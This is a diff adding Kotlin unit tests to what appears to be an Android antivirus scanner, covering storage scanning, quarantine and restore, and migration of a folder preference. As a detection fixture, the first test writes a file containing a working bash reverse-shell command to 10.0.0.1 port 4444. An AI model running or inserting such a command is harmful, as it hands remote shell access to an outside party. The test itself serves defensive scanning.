@@ -51,4 +51,39 @@ class DeviceScannerTest {
         store.save(result)
         assertEquals(result, store.load())
     }
+
+    @Test fun scansStorageAsFilesAndQuarantinesAndRestores() {
+        val root = java.io.File(ctx.cacheDir, "storage").apply { deleteRecursively(); mkdirs() }
+        java.io.File(root, "Download").mkdirs()
+        java.io.File(root, "Download/notes.txt").writeText("hello")
+        val bad = java.io.File(root, "Download/x.sh").apply { writeText("#!/bin/sh\nbash -i >& /dev/" + "tcp/10.0.0.1/4444 0>&1\n") }
+        // Other apps' private data is not shared storage and is skipped.
+        java.io.File(root, "Android/data/com.other").mkdirs()
+        java.io.File(root, "Android/data/com.other/y.sh").writeText(bad.readText())
+
+        val s = DeviceScanner(ctx)
+        val (count, found) = s.scanStorage(root, {})
+        assertEquals(2, count)
+        val item = found.single()
+        assertEquals("x.sh", item.name)
+        assertEquals(Level.THREAT, item.level)
+
+        val moved = s.quarantine(item)!!
+        assertTrue(!bad.exists())
+        java.io.File(root, "Download/x.sh").writeText("a new file with the same name")
+        assertEquals("x.sh", s.restore(moved.quarantinedId!!).getOrThrow())
+        // The restored copy doesn't overwrite the newer file.
+        assertTrue(java.io.File(root, "Download/x (1).sh").readText().contains("bash -i"))
+        assertEquals("a new file with the same name", java.io.File(root, "Download/x.sh").readText())
+    }
+
+    @Test fun foldersPreferenceMigratesOldSingleFolder() {
+        val sp = ctx.getSharedPreferences("bloodstone", android.content.Context.MODE_PRIVATE)
+        sp.edit().clear().putString("folder", "content://tree/a").putString("folder_name", "Download").commit()
+        val prefs = dev.bloodstone.av.data.Prefs(ctx)
+        assertEquals(listOf("Download"), prefs.folders.map { it.name })
+        prefs.folders = prefs.folders + dev.bloodstone.av.data.Folder(android.net.Uri.parse("content://tree/b"), "DCIM")
+        assertEquals(listOf("Download", "DCIM"), dev.bloodstone.av.data.Prefs(ctx).folders.map { it.name })
+        assertTrue(!sp.contains("folder"))
+    }
 }
